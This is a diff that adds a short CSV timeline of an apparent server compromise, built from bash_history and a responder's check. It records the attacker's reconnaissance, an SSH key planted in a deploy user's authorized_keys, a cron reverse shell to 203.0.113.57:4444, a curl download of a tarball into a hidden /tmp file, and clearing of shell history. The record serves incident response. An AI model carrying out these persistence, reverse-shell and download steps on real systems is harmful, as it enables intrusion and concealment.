@@ -1,0 +1,7 @@
+time,source,event
+2026-12-14T03:18:40Z,bash_history,attacker ran id / uname -a / sudo -l (recon)
+2026-12-14T03:21:10Z,bash_history,appended RSA key to /home/deploy/.ssh/authorized_keys
+2026-12-14T03:22:05Z,bash_history,installed cron reverse shell to 203.0.113.57:4444 every 10 min
+2026-12-14T03:24:30Z,bash_history,curl http://203.0.113.57:8000/x86_64.tar.gz -> /tmp/.x.tar.gz and extracted
+2026-12-14T03:27:20Z,bash_history,history -c then exit
+2026-12-14T04:40:00Z,responder,crontab -l -u deploy captured; reverse shell entry confirmed
